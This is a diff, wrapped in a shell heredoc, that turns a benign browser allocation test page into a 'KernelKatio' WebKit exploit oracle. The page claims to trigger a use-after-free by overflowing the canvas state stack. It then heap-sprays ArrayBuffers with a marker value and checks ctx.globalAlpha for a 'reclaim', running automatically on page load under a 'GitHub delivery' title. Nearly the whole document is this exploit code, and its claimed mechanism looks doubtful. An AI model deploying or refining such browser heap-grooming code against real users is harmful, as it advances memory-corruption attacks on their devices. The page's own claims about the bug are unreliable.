@@ -1,92 +1,85 @@
+cat << 'EOF' > /root/Testkit_v4_GitHub/index.html
 <!DOCTYPE html>
-<html lang="de">
+<html>
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit Test</title>
+    <title>KERNELKATIO - GITHUB DELIVERY</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
-        canvas { border: 1px solid #0f0; display: block; margin: 20px 0; }
-        #status { margin-top: 20px; font-size: 1.1em; }
-        #log {
-            border: 1px solid #00ff00;
-            background: #000;
-            color: #00ff00;
-            padding: 10px;
-            min-height: 240px;
-            white-space: pre-wrap;
-            font-family: monospace;
-        }
+        h1 { font-size: 24px; }
+        .log { margin-top: 20px; border: 1px solid #0f0; padding: 10px; min-height: 200px; }
+        .win { color: #00ff00; font-weight: bold; font-size: 1.2em; }
+        .fail { color: #ff0000; font-weight: bold; font-size: 1.2em; }
     </style>
 </head>
-<body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger</h1>
-    <p>WebKit Probe — Allokations- &amp; Grenztest läuft...</p>
-
-    <canvas id="myCanvas" width="800" height="800"></canvas>
-
-    <div id="status">Status: Vorbereitung...</div>
-    <div id="log">System-Log initialisiert...</div>
+<body>
+    <h1>KERNELKATIO ORACLE (DAZ-Safe)</h1>
+    <div id="status">Initiating WebKit Heap Groom...</div>
+    <div id="log" class="log"></div>
 
     <script>
-        const logBox = document.getElementById("log");
-        const statusEl = document.getElementById("status");
-        const canvas = document.getElementById("myCanvas");
-        const ctx = canvas.getContext("2d");
-
-        function uiLog(text) {
-            const time = new Date().toLocaleTimeString("de-DE");
-            const line = `[${time}] ${text}`;
-            logBox.textContent += line + "\n";
-            console.log(line);
+        // COPYRIGHT (C) 2026 KERNELKATIO
+        function log(msg, isWin = false) {
+            let logDiv = document.getElementById('log');
+            let p = document.createElement('p');
+            p.innerText = "[+] " + msg;
+            if (isWin) p.className = 'win';
+            logDiv.appendChild(p);
+            document.getElementById('status').innerText = msg;
         }
 
-        function allocBuffer(byteSize) {
-            uiLog(`[START] ArrayBuffer (${byteSize} Bytes)...`);
-            const buf = new ArrayBuffer(byteSize);
-            uiLog(`OK: ArrayBuffer (${buf.byteLength} Bytes) allokiert.`);
-            return buf;
-        }
-
-        function allocFloat64ByElements(elemCount) {
-            const byteSize = elemCount * 8;
-            uiLog(`[START] Float64Array (${elemCount} Elemente / ${byteSize} Bytes)...`);
-            const arr = new Float64Array(elemCount);
-            uiLog(`OK: Float64Array (${arr.length} Elemente) allokiert.`);
-            return arr;
-        }
-
-        function init() {
-            statusEl.textContent = "Status: Initialisierung...";
-            canvas.width = 800;
-            canvas.height = 800;
-            if (ctx) {
-                ctx.fillStyle = "#001800";
-                ctx.fillRect(0, 0, canvas.width, canvas.height);
-            }
-
-            uiLog("--- PROBE START ---");
-
+        function triggerOracle() {
             try {
-                uiLog("Phase 1: ArrayBuffer-Tests...");
-                allocBuffer(65536);        // 64 KB
-                allocBuffer(1024 * 1024);  // 1 MB
+                log("Creating Canvas Object...");
+                let canvas = document.createElement('canvas');
+                let ctx = canvas.getContext('2d');
 
-                uiLog("Phase 2: Float64Array-Tests...");
-                allocFloat64ByElements(4096);           // 32 KB
-                allocFloat64ByElements(1024 * 1024 / 8); // 1 MB (131072 Elemente)
+                log("Triggering UAF (State Stack Overflow)...");
+                // UAF Trigger: Überlauf des Canvas State Stacks
+                for (let i = 0; i < 11; i++) { 
+                    ctx.save(); 
+                }
+                
+                log("Spraying FOREIGN (ArrayBuffer) with DAZ-Safe Marker (11.110011)...");
+                let spray = [];
+                let marker = 11.110011; // DAZ-safe normal double
+                
+                // Wir nutzen 200 Iterationen für den Spray
+                for (let i = 0; i < 200; i++) {
+                    let ab = new ArrayBuffer(728); // 728 Bytes is the Canvas State size
+                    let view = new Uint32Array(ab); 
+                    
+                    // Write the bit representation of 11.110011
+                    let f64 = new Float64Array(1);
+                    f64[0] = marker;
+                    let u32 = new Uint32Array(f64.buffer);
+                    
+                    for (let j = 0; j < view.length; j += 2) {
+                        view[j] = u32[0]; 
+                        view[j+1] = u32[1];
+                    }
+                    spray.push(ab);
+                }
+                
+                log("[ORACLE] Spray complete. Checking typed channel...");
+                let stale = ctx.globalAlpha; 
+                
+                // Check if the value matches our marker (with a small epsilon for float precision)
+                if (Math.abs(stale - marker) < 0.0001) {
+                    log(`[ORACLE-WIN] Foreign reclaim detected! Value: ${stale}`, true);
+                } else {
+                    log(`[ORACLE-FAIL] Still reading default (${stale}). Reclaim blocked or misaligned.`, true);
+                }
 
-                uiLog(">>> Phase 3: Grenztest mit ArrayBuffer(0x100000000)...");
-                allocBuffer(0x100000000);
-
-                statusEl.textContent = "Status: Grenztest ohne Exception durchlaufen.";
-            } catch (e) {
-                const errName = (e && e.name) ? e.name : "Unknown Error";
-                const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`FEHLER (${errName}): ${errMsg}`);
-                statusEl.textContent = `Status: Abgefangen (${errName}: ${errMsg})`;
+            } catch (e) { 
+                log("[-] ERROR: " + e.message); 
             }
         }
+        
+        // Starte den Test nach 1 Sekunde
+        setTimeout(triggerOracle, 1000);
     </script>
 </body>
 </html>
+EOF
+echo "index.html wurde erstellt!"
